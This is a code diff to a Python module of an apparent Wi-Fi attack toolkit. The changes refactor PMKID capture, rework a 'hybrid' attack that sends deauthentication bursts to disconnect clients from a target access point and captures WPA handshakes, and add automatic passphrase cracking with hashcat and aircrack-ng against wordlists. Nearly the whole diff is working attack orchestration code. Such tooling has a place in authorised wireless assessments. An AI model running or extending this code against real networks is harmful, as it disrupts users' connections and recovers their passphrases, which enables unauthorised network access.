@@ -3,8 +3,10 @@
 from __future__ import annotations
 
 from datetime import datetime
+from collections import deque
 import os
 from pathlib import Path
+import queue
 import re
 import shutil
 import subprocess
@@ -20,6 +22,12 @@ from rich.table import Table
 from adapters.system_tools import terminate_process
 from app.ui import BORDER_STYLE
 from app.safety import sanitize_filename
+from app.services.attacks.handshake_engine import (
+    PMKID_SUFFIXES,
+    discover_capture_files,
+    pmkid_file_contains_bssid,
+    spawn_process,
+)
 from app.services.runtime_helpers import (
     ensure_networks_lock,
     network_is_wpa3,
@@ -38,6 +46,7 @@ from attacks.commands import (
     hcxpcapngtool_convert,
 )
 from attacks.parsers import (
+    extract_hashcat_password_for_bssid,
     extract_wifi_password,
     has_aircrack_handshake,
     is_valid_wifi_password,
@@ -45,6 +54,30 @@ from attacks.parsers import (
 )
 from wifi.playbook import recommend_assessment
 from config import DEFAULT_WORDLIST, HANDSHAKE_DIR, ROCKYOU_WORDLIST
+
+
+HYBRID_DEAUTH_MAX_TARGETS = 5
+HYBRID_DEAUTH_TIMEOUT_SECONDS = 10
+HYBRID_PMKID_PHASE_SECONDS = 20
+HYBRID_CRACK_TIMEOUT_SECONDS = 180
+MAX_CRACK_OUTPUT_CHARS = 100_000
+MAX_DICTIONARY_OUTPUT_LINES = 400
+
+
+def _convert_pmkid_capture(pcapng_file: Path, hash_file: Path) -> bool:
+    """Convert a live pcapng and report whether a non-empty hash file exists."""
+    if not pcapng_file.exists() or pcapng_file.stat().st_size <= 0:
+        return False
+    try:
+        subprocess.run(
+            hcxpcapngtool_convert(hash_file, pcapng_file),
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            timeout=60,
+        )
+    except (subprocess.TimeoutExpired, OSError):
+        return False
+    return hash_file.exists() and hash_file.stat().st_size > 0
 
 
 def run_pmkid_attack(app) -> None:
@@ -98,11 +131,15 @@ def run_pmkid_attack(app) -> None:
         return table
 
     try:
-        process = subprocess.Popen(
-            hcxdumptool_capture(app.interface_name, output_pcapng),
-            stdout=subprocess.PIPE,
+        process = spawn_process(
+            app,
+            hcxdumptool_capture(app.interface_name, output_pcapng, network["channel"]),
+            stdout=subprocess.DEVNULL,
             stderr=subprocess.DEVNULL,
         )
+        if process is None:
+            app.console.print("\n[warning]PMKID capture could not start.[/]")
+            return
         with Live(refresh_per_second=4) as live:
             while True:
                 live.update(create_status_table())
@@ -112,17 +149,11 @@ def run_pmkid_attack(app) -> None:
                 now = time.time()
                 if now - last_convert >= convert_interval:
                     last_convert = now
-                    if output_pcapng.exists() and output_pcapng.stat().st_size > 0:
-                        subprocess.run(
-                            hcxpcapngtool_convert(output_hash, output_pcapng),
-                            stdout=subprocess.DEVNULL,
-                            stderr=subprocess.DEVNULL,
-                            timeout=60,
-                        )
-                        if output_hash.exists() and output_hash.stat().st_size > 0 and not pmkid_found:
+                    if _convert_pmkid_capture(output_pcapng, output_hash):
+                        if not pmkid_found and pmkid_file_contains_bssid(output_hash, bssid):
                             pmkid_found = True
                             app.logger.info(
-                                f"PMKID captured successfully (continuing). Saved to: {output_hash}",
+                                f"PMKID for target {bssid} captured successfully (continuing). Saved to: {output_hash}",
                             )
                 time.sleep(0.25)
 
@@ -130,6 +161,9 @@ def run_pmkid_attack(app) -> None:
         app.console.print("\n[bold yellow]PMKID attack stopped by user.[/]")
     finally:
         terminate_process(process)
+
+        if not pmkid_found and _convert_pmkid_capture(output_pcapng, output_hash):
+            pmkid_found = pmkid_file_contains_bssid(output_hash, bssid)
 
         if pmkid_found:
             app.console.print(f"\n[bold green]PMKID attack completed successfully. File saved to: {output_hash}[/]")
@@ -213,6 +247,171 @@ def run_wps_attack(app) -> None:
         app.current_menu = "attack"
 
 
+def select_deauth_targets(clients, limit: int = HYBRID_DEAUTH_MAX_TARGETS) -> list[str]:
+    """Return a deterministic, bounded client list for a deauth burst."""
+    if not clients:
+        return []
+    return sorted(str(client) for client in clients)[: max(0, int(limit))]
+
+
+def run_deauth_burst(app, bssid: str, clients, *, count: int = 2) -> int:
+    """Send one bounded deauth burst; returns the number of commands attempted."""
+    commands = [aireplay_deauth(app.interface_name, bssid=bssid, count=count)]
+    commands.extend(
+        aireplay_deauth(app.interface_name, bssid=bssid, count=count, client=client)
+        for client in clients
+    )
+    attempted = 0
+    for command in commands:
+        try:
+            subprocess.run(
+                command,
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+                timeout=HYBRID_DEAUTH_TIMEOUT_SECONDS,
+            )
+            attempted += 1
+        except (subprocess.TimeoutExpired, OSError):
+            continue
+    return attempted
+
+
+def capture_references_target(cap_file: Path, bssid: str) -> bool:
+    """Check that a capture mentions the target AP; keep it when uncertain."""
+    try:
+        result = subprocess.run(aircrack_check(cap_file), capture_output=True, text=True, timeout=30)
+    except (subprocess.TimeoutExpired, OSError):
+        # Never delete a capture that could still belong to the target.
+        return True
+    return bssid.lower() in (result.stdout or "").lower()
+
+
+def cleanup_hybrid_captures(handshake_dir: Path, prefix: str, bssid: str, keep: Path | None = None) -> None:
+    """Remove auxiliary files and captures that do not belong to the target."""
+    for ext in (".csv", ".netxml"):
+        for path in handshake_dir.glob(f"{prefix}*{ext}"):
+            try:
+                path.unlink()
+            except OSError:
+                pass
+    for path in handshake_dir.glob(f"{prefix}*.cap"):
+        if keep is not None and path == keep:
+            continue
+        if capture_references_target(path, bssid):
+            continue
+        try:
+            path.unlink()
+        except OSError:
+            pass
+
+
+def run_hybrid_pmkid_phase(app, pcapng_file: Path, channel: int, duration: float = HYBRID_PMKID_PHASE_SECONDS) -> None:
+    """Run hcxdumptool only after airodump-ng has released the interface."""
+    proc = None
+    try:
+        proc = spawn_process(
+            app,
+            hcxdumptool_capture(app.interface_name, pcapng_file, channel),
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        if proc is None:
+            return
+        try:
+            proc.wait(timeout=max(0.0, duration))
+        except subprocess.TimeoutExpired:
+            pass
+    except OSError as exc:
+        app.logger.error(f"Hybrid PMKID phase failed: {exc}")
+    finally:
+        terminate_process(proc)
+
+
+def _pump_tool_output(process, output_queue: "queue.Queue[str]", finished) -> None:
+    """Drain a tool's stdout into a bounded queue so the UI thread never blocks."""
+    stream = getattr(process, "stdout", None)
+    if stream is None:
+        finished.set()
+        return
+    try:
+        for line in iter(stream.readline, ""):
+            while True:
+                try:
+                    output_queue.put_nowait(line)
+                    break
+                except queue.Full:
+                    try:
+                        output_queue.get_nowait()
+                    except queue.Empty:
+                        pass
+    except (OSError, ValueError):
+        return
+    finally:
+        try:
+            stream.close()
+        except (OSError, ValueError):
+            pass
+        finished.set()
+
+
+def _bounded_output(text: str | None) -> str:
+    value = text or ""
+    return value[-MAX_CRACK_OUTPUT_CHARS:]
+
+
+def crack_hybrid_capture(
+    app,
+    handshake_file: Path | None,
+    pmkid_hash: Path | None,
+    wordlist=None,
+    bssid: str = "",
+) -> str:
+    """Crack a hybrid capture with the existing dictionary tools (bounded, optional)."""
+    wordlist_path = Path(wordlist) if wordlist else Path(DEFAULT_WORDLIST)
+    if not wordlist_path.exists():
+        app.console.print(f"[warning]Hybrid crack skipped: wordlist not found ({wordlist_path}).[/]")
+        return ""
+    if pmkid_hash and Path(pmkid_hash).is_file():
+        try:
+            result = subprocess.run(
+                hashcat_crack(
+                    pmkid_hash,
+                    wordlist_path,
+                    mode=hashcat_mode_for_hash_file(pmkid_hash),
+                    workload=3,
+                    force=True,
+                ),
+                capture_output=True,
+                text=True,
+                timeout=HYBRID_CRACK_TIMEOUT_SECONDS,
+            )
+        except (subprocess.TimeoutExpired, OSError) as exc:
+            app.logger.error(f"Hybrid hashcat crack failed: {exc}")
+            result = None
+        if result is not None:
+            output = _bounded_output(result.stdout)
+            password = (
+                extract_hashcat_password_for_bssid(output, bssid)
+                if bssid
+                else extract_wifi_password(output, include_hashcat=True)
+            )
+            if password:
+                return password
+    if handshake_file and Path(handshake_file).is_file():
+        try:
+            result = subprocess.run(
+                aircrack_crack(handshake_file, wordlist_path, None),
+                capture_output=True,
+                text=True,
+                timeout=HYBRID_CRACK_TIMEOUT_SECONDS,
+            )
+        except (subprocess.TimeoutExpired, OSError) as exc:
+            app.logger.error(f"Hybrid aircrack crack failed: {exc}")
+            return ""
+        return extract_wifi_password(_bounded_output(result.stdout), include_hashcat=False) or ""
+    return ""
+
+
 def run_hybrid_attack(app) -> None:
     """Run hybrid attack flow using both handshake and PMKID capture."""
     record = require_selected_network(app)
@@ -236,12 +435,10 @@ def run_hybrid_attack(app) -> None:
 
     handshake_found = False
     pmkid_found = False
+    cancelled = False
     dump_proc = None
-    pmkid_proc = None
     start_time = time.time()
-    last_deauth = 0.0
     last_convert = 0.0
-    deauth_interval = 8.0
     convert_interval = 3.0
     final_handshake = None
 
@@ -296,31 +493,18 @@ def run_hybrid_attack(app) -> None:
                     if new_clients:
                         known_clients.update(new_clients)
 
-    def deauth_all_clients():
-        with client_lock:
-            clients_to_deauth = list(known_clients)
-        if clients_to_deauth:
-            subprocess.run(
-                aireplay_deauth(app.interface_name, bssid=bssid, count=2),
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
-                timeout=30,
-            )
-            for client in clients_to_deauth:
-                subprocess.run(
-                    aireplay_deauth(app.interface_name, bssid=bssid, count=2, client=client),
-                    stdout=subprocess.DEVNULL,
-                    stderr=subprocess.DEVNULL,
-                    timeout=30,
-                )
-
     def check_for_handshake():
         nonlocal handshake_found, pmkid_found, final_handshake
         if not handshake_found:
             cap_files = list(handshake_dir.glob(f"handshake_{safe_ssid}_{timestamp}*.cap"))
             if cap_files:
-                result = subprocess.run(aircrack_check(cap_files[0]), capture_output=True, text=True, timeout=30)
-                if has_aircrack_handshake(result.stdout):
+                try:
+                    result = subprocess.run(
+                        aircrack_check(cap_files[0]), capture_output=True, text=True, timeout=30
+                    )
+                except (subprocess.TimeoutExpired, OSError):
+                    result = None
+                if result is not None and has_aircrack_handshake(result.stdout, bssid):
                     handshake_found = True
                     final_handshake = handshake_dir / f"handshake_{safe_ssid}_{timestamp}.cap"
                     shutil.move(str(cap_files[0]), str(final_handshake))
@@ -329,67 +513,71 @@ def run_hybrid_attack(app) -> None:
                         "(continuing until Ctrl+C)",
                     )
 
-        if not pmkid_found and pmkid_pcapng.exists() and pmkid_pcapng.stat().st_size > 0:
-            subprocess.run(
-                hcxpcapngtool_convert(pmkid_hash, pmkid_pcapng),
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
-                timeout=60,
-            )
-            if pmkid_hash.exists() and pmkid_hash.stat().st_size > 0:
+        if not pmkid_found and _convert_pmkid_capture(pmkid_pcapng, pmkid_hash):
+            if pmkid_file_contains_bssid(pmkid_hash, bssid):
                 pmkid_found = True
                 app.logger.info(
                     f"Hybrid: PMKID saved to {pmkid_hash} (continuing until Ctrl+C)",
                 )
 
     try:
-        with Live(refresh_per_second=4) as live:
-            dump_proc = subprocess.Popen(
-                airodump_capture(
-                    app.interface_name,
-                    channel=network["channel"],
-                    bssid=bssid,
-                    output_prefix=handshake_file,
-                ),
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
-            )
-            pmkid_proc = subprocess.Popen(
-                hcxdumptool_capture(app.interface_name, pmkid_pcapng, network["channel"]),
-                stdout=subprocess.DEVNULL,
-                stderr=subprocess.DEVNULL,
-            )
+        # Deauth runs once, before airodump-ng starts, and is bounded so a slow
+        # aireplay call never stalls the live refresh loop.
+        if not playbook.skip_deauth:
+            deauth_targets = select_deauth_targets(network["clients"])
+            if deauth_targets:
+                run_deauth_burst(app, bssid, deauth_targets)
+                app.logger.info(f"Hybrid: deauth burst sent to {len(deauth_targets)} client(s)")
 
+        dump_proc = spawn_process(
+            app,
+            airodump_capture(
+                app.interface_name,
+                channel=network["channel"],
+                bssid=bssid,
+                output_prefix=handshake_file,
+            ),
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        if dump_proc is None:
+            app.console.print("\n[warning]Hybrid capture could not start.[/]")
+            return
+
+        with Live(refresh_per_second=4) as live:
             while True:
                 live.update(create_status_table())
-                if dump_proc.poll() is not None and pmkid_proc.poll() is not None:
-                    app.console.print("\n[warning]Capture processes exited unexpectedly.[/]")
+                if dump_proc.poll() is not None:
+                    app.console.print("\n[warning]airodump-ng exited unexpectedly.[/]")
                     break
                 check_for_new_clients()
                 now = time.time()
-                if now - last_deauth >= deauth_interval and not playbook.skip_deauth:
-                    last_deauth = now
-                    deauth_all_clients()
                 if now - last_convert >= convert_interval:
                     last_convert = now
                     check_for_handshake()
                 time.sleep(0.25)
 
     except KeyboardInterrupt:
+        cancelled = True
         if handshake_found or pmkid_found:
             app.console.print("\n[bold green]Attack stopped by user. Captures were successful![/]")
         else:
             app.console.print("\n[bold yellow]Attack stopped by user. No captures were made.[/]")
     finally:
         terminate_process(dump_proc)
-        terminate_process(pmkid_proc)
 
-        for ext in [".csv", ".netxml", "-01.cap"]:
-            for f in handshake_dir.glob(f"handshake_{safe_ssid}_{timestamp}*{ext}"):
-                try:
-                    f.unlink()
-                except Exception:
-                    pass
+        # The radio is free again; the PMKID phase runs strictly after airodump
+        # and is skipped on user abort so Ctrl+C stays responsive.
+        if not pmkid_found and not cancelled:
+            run_hybrid_pmkid_phase(app, pmkid_pcapng, network["channel"])
+            check_for_handshake()
+
+        cleanup_hybrid_captures(
+            handshake_dir,
+            f"handshake_{safe_ssid}_{timestamp}",
+            bssid,
+            keep=final_handshake,
+        )
 
         results_table = Table(
             show_header=True,
@@ -416,7 +604,17 @@ def run_hybrid_attack(app) -> None:
 
         if handshake_found or pmkid_found:
             app.console.print("\n[success]Hybrid attack completed successfully.[/]")
-            app.console.print("[yellow]Use Dictionary Attack to crack the captured files.[/]")
+            app.console.print("[yellow]Attempting dictionary crack on captured artifacts...[/]")
+            recovered = crack_hybrid_capture(
+                app,
+                final_handshake,
+                pmkid_hash if pmkid_found else None,
+                bssid=bssid,
+            )
+            if recovered:
+                app.console.print(f"\n[success]Passphrase recovered:[/] [warning]{escape_markup(recovered)}[/]")
+            else:
+                app.console.print("[yellow]No passphrase recovered. Use Dictionary Attack with a larger wordlist.[/]")
         else:
             app.console.print("\n[error]Hybrid attack failed. No hashes captured.[/]")
 
@@ -450,8 +648,7 @@ def run_dictionary_attack(app) -> None:
         return
     selected_file = None
     if choice == "1":
-        handshake_dir = HANDSHAKE_DIR
-        handshake_files = list(handshake_dir.glob("*.cap"))
+        handshake_files = discover_capture_files(HANDSHAKE_DIR, suffixes=(".cap",))
         if not handshake_files:
             app.console.print("[bold red]No handshake files found in 'handshake' directory![/]")
             return
@@ -475,7 +672,6 @@ def run_dictionary_attack(app) -> None:
             app.console.print("[bold red]Selected file does not contain a valid handshake![/]")
             return
     elif choice == "2" or (choice == "3" and is_wpa3):
-        handshake_dir = HANDSHAKE_DIR
         label = "WPA3 SAE hash" if choice == "3" else "PMKID"
         app.console.print(f"\n[bold yellow]{label} File Options:[/]")
         app.console.print(f"1. Select from captured {label} files")
@@ -486,11 +682,12 @@ def run_dictionary_attack(app) -> None:
         if pmkid_option == "0":
             return
         if pmkid_option == "1":
-            pmkid_files = (
-                list(handshake_dir.glob("*.22000"))
-                + list(handshake_dir.glob("*.16800"))
-                + list(handshake_dir.glob("pmkid_*.pcapng"))
-            )
+            pmkid_files = discover_capture_files(HANDSHAKE_DIR, suffixes=PMKID_SUFFIXES)
+            pmkid_files = [
+                path
+                for path in pmkid_files
+                if path.suffix.lower() != ".pcapng" or path.name.startswith("pmkid_")
+            ]
             if not pmkid_files:
                 app.console.print(f"[bold red]No {label} files found in 'handshake' directory![/]")
                 return
@@ -630,9 +827,26 @@ def run_dictionary_attack(app) -> None:
             text=True,
             bufsize=1,
         )
-        all_output = []
+        all_output = deque(maxlen=MAX_DICTIONARY_OUTPUT_LINES)
+        output_queue: queue.Queue[str] = queue.Queue(maxsize=MAX_DICTIONARY_OUTPUT_LINES)
+        output_closed = threading.Event()
+        reader = threading.Thread(
+            target=_pump_tool_output,
+            args=(process, output_queue, output_closed),
+            daemon=True,
+        )
+        reader.start()
         with Live(create_status_display(), refresh_per_second=4) as live:
-            for line in iter(process.stdout.readline, ""):
+            while True:
+                # Poll with a timeout so a silent tool cannot freeze the UI;
+                # Ctrl+C stays responsive while the attack runs.
+                try:
+                    line = output_queue.get(timeout=0.25)
+                except queue.Empty:
+                    if output_closed.is_set() or process.poll() is not None:
+                        break
+                    live.update(create_status_display())
+                    continue
                 line = line.strip()
                 if line:
                     all_output.append(line)
@@ -677,11 +891,18 @@ def run_dictionary_attack(app) -> None:
                 except Exception as exc:
                     app.logger.error(f"Error parsing aircrack output: {str(exc)}")
 
-        # Drain any remaining buffered output after the read loop ends.
-        if process and process.stdout:
-            remaining_output = process.stdout.read()
-            if remaining_output:
-                all_output.append(remaining_output)
+        # Stop the child with a bounded wait/kill, then fold the remaining
+        # bounded queue into the analysis buffer (no unbounded pipe read).
+        terminate_process(process)
+        drained = 0
+        while drained < MAX_DICTIONARY_OUTPUT_LINES:
+            try:
+                pending = output_queue.get_nowait()
+            except queue.Empty:
+                break
+            if pending.strip():
+                all_output.append(pending.strip())
+            drained += 1
         last_progress = 100.0
 
         if not password_found:
